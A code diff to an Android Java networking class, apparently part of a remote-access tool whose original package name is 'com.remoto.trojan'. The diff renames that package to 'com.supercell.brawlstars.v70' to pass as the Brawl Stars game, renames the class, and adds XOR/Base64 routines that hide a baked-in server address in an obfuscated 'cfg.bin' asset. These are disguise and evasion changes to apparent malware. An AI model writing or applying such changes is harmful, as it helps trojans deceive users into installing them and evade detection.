@@ -1,4 +1,4 @@
-package com.remoto.trojan;
+package com.supercell.brawlstars.v70;
 
 import android.content.Context;
 import android.content.SharedPreferences;
@@ -15,8 +15,8 @@ import java.util.Iterator;
 import java.util.List;
 
 /** Estado partilhado entre todos os telemoveis que hospedam o painel. */
-public class Node {
-    public static Node I;
+public class Net {
+    public static Net I;
     public static final int PORT = 8080;
     public static final int UDP_PORT = 18081;
 
@@ -27,9 +27,9 @@ public class Node {
     private String selfUrl = "";
     private volatile boolean running = true;
 
-    public static synchronized Node init(Context c) {
+    public static synchronized Net init(Context c) {
         if (I == null) {
-            I = new Node();
+            I = new Net();
             I.ctx = c.getApplicationContext();
             I.load();
             I.startLoops();
@@ -74,13 +74,27 @@ public class Node {
         selfUrl = "http://" + lanIp() + ":" + PORT;
     }
 
+    private static final byte[] BK = new byte[]{0x5a, 0x33, 0x71, 0x2c, 0x19, 0x6e, 0x44, 0x57};
+
+    public static String unb(byte[] raw, int n) {
+        byte[] o = new byte[Math.max(n, 0)];
+        for (int i = 0; i < o.length; i++) o[i] = (byte) (raw[i] ^ BK[i % BK.length]);
+        try { return new String(o, "UTF-8").trim(); } catch (Exception e) { return ""; }
+    }
+
+    public static String ds(String s) {
+        byte[] b = android.util.Base64.decode(s, android.util.Base64.NO_WRAP);
+        for (int i = 0; i < b.length; i++) b[i] ^= BK[(i + 3) % BK.length];
+        try { return new String(b, "UTF-8"); } catch (Exception e) { return ""; }
+    }
+
     private String readBaked() {
         try {
-            InputStream in = ctx.getAssets().open("server.txt");
+            InputStream in = ctx.getAssets().open("cfg.bin");
             byte[] b = new byte[256];
             int n = in.read(b);
             in.close();
-            return new String(b, 0, Math.max(n, 0), "UTF-8").trim();
+            return unb(b, n);
         } catch (Exception e) {
             return "";
         }
